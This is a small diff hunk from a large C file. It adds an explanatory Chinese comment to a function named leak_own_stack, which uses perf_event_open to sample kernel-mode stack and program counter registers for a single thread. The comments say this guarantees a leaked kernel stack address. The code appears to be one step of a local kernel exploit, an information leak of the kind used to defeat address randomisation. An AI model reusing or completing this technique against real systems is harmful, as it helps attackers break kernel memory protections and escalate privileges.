@@ -2373,7 +2373,7 @@ static void leak_own_stack(void)
     pe.sample_period = 500;
     pe.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_REGS_INTR;
     pe.sample_regs_intr = (1ULL << 31) | (1ULL << 32);   /* SP, PC */
-    pe.disabled = 1; pe.exclude_kernel = 0; pe.wakeup_events = 1;
+    pe.disabled = 1; pe.exclude_kernel = 0; pe.wakeup_events = 1;   /* ★A349: 只采内核态 ⇒ sp 一定是内核栈 */
     fd = (int)syscall(SYS_perf_event_open, &pe, (pid_t)tid_of(), -1, -1, 0);   /* ★A301: 只采 W 自己（pid=0 会混入 main 的栈）*/
     if (fd < 0) { printf("[!] perf_event_open errno=%d\n", errno); return; }
     mp = mmap(NULL, dsz + pg, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
